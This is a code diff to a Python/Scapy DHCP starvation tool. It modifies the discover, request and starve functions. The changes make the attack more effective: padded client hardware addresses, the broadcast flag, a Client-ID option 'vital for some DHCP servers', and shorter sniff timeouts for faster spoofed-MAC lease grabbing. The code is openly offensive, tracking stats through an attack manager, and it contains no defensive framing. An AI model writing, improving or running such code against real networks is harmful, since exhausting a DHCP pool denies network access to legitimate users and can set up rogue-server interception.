@@ -28,26 +28,32 @@ def emit_event(event_type, message, details=None):
 def dhcp_discover(spoofed_mac, i_face):
     """
     Send DHCP discover from the spoofed MAC address (broadcast)
-    
-    :param spoofed_mac: fake MAC address
-    :param i_face: the system's network interface for the attack
     """
     try:
         ip_dest = '255.255.255.255'
         mac_dest = "ff:ff:ff:ff:ff:ff"
         
+        # MAC to bytes (6 bytes)
+        mac_bytes = bytes.fromhex(str(spoofed_mac).replace(':', ''))
+        # CHADDR must be 16 bytes (6 bytes MAC + 10 bytes padding)
+        chaddr = mac_bytes + b'\x00' * 10
+        
         dsc = Ether(src=str(spoofed_mac), dst=mac_dest, type=0x0800)
         dsc /= IP(src='0.0.0.0', dst=ip_dest)
         dsc /= UDP(sport=68, dport=67)
-        dsc /= BOOTP(chaddr=bytes.fromhex(str(spoofed_mac).replace(':', '')),
+        dsc /= BOOTP(chaddr=chaddr,
                      xid=random.randint(1, 1000000000),
-                     flags=0xFFFFFF)
-        dsc /= DHCP(options=[("message-type", "discover"), "end"])
+                     flags=0x8000) # Broadcast flag
+        
+        # Add Client-ID (Option 61) - vital for some DHCP servers
+        dsc /= DHCP(options=[("message-type", "discover"), 
+                             ("client_id", b'\x01' + mac_bytes), # \x01 is for Ethernet type
+                             "end"])
         
         sendp(dsc, iface=i_face, verbose=False)
         
         attack_manager.increment_stat('discovers_sent')
-        emit_event('discover', f'DHCP Discover sent from {spoofed_mac}', 
+        emit_event('discover', f'DHCP Discover sent: {spoofed_mac}', 
                   {'mac': str(spoofed_mac), 'interface': i_face})
         
     except Exception as e:
@@ -57,30 +63,32 @@ def dhcp_discover(spoofed_mac, i_face):
 def dhcp_request(req_ip, spoofed_mac, server_ip, i_face):
     """
     Send DHCP request for a specific IP from the spoofed MAC address (broadcast)
-    
-    :param req_ip: IP requested by the attacker for the fake MAC address
-    :param spoofed_mac: fake MAC address
-    :param server_ip: DHCP server's IP
-    :param i_face: the system's network interface for the attack
     """
     try:
         ip_dest = '255.255.255.255'
         mac_dest = "ff:ff:ff:ff:ff:ff"
         
+        # MAC to bytes
+        mac_bytes = bytes.fromhex(str(spoofed_mac).replace(':', ''))
+        chaddr = mac_bytes + b'\x00' * 10
+        
         req = Ether(src=str(spoofed_mac), dst=mac_dest)
         req /= IP(src="0.0.0.0", dst=ip_dest)
         req /= UDP(sport=68, dport=67)
-        req /= BOOTP(chaddr=bytes.fromhex(str(spoofed_mac).replace(':', '')),
-                     xid=random.randint(1, 1000000000))
+        req /= BOOTP(chaddr=chaddr,
+                     xid=random.randint(1, 1000000000),
+                     flags=0x8000) # Broadcast flag
+        
         req /= DHCP(options=[("message-type", "request"),
                              ("server_id", server_ip),
                              ("requested_addr", req_ip),
+                             ("client_id", b'\x01' + mac_bytes),
                              "end"])
         
         sendp(req, iface=i_face, verbose=False)
         
         attack_manager.increment_stat('requests_sent')
-        emit_event('request', f'DHCP Request sent for IP {req_ip}', 
+        emit_event('request', f'DHCP Request sent: {req_ip}', 
                   {'ip': req_ip, 'mac': str(spoofed_mac), 'server': server_ip})
         
     except Exception as e:
@@ -148,21 +156,21 @@ def starve(target_ip=None, i_face=None, persistent=False):
             
             while not attack_manager.should_stop():
                 if persistent:
-                    # Persistent mode: retry indefinitely
-                    p = sniff(count=1, filter="udp and (port 67 or 68)", timeout=3, iface=i_face)
+                    # Persistent mode: retry indefinitely with shorter timeout
+                    p = sniff(count=1, filter="udp and (port 67 or 68)", timeout=1, iface=i_face)
                     if not len(p):
-                        emit_event('warning', 'No DHCP offer received, retrying...')
+                        emit_event('info', 'Searching for DHCP offer...')
                         dhcp_discover(spoofed_mac=mac, i_face=i_face)
                         continue
                 else:
                     # Non-persistent mode: retry 3 times max
-                    p = sniff(count=1, filter="udp and (port 67 or 68)", timeout=3, iface=i_face)
+                    p = sniff(count=1, filter="udp and (port 67 or 68)", timeout=1, iface=i_face)
                     if not len(p):
                         if counter >= 3:
-                            emit_event('info', 'No response after 3 attempts, moving to next MAC')
+                            emit_event('info', 'No response after 3 attempts')
                             break
                         counter += 1
-                        emit_event('warning', f'Retry {counter}/3: No response')
+                        emit_event('warning', f'Retry {counter}/3...')
                         dhcp_discover(spoofed_mac=mac, i_face=i_face)
                         continue
                 
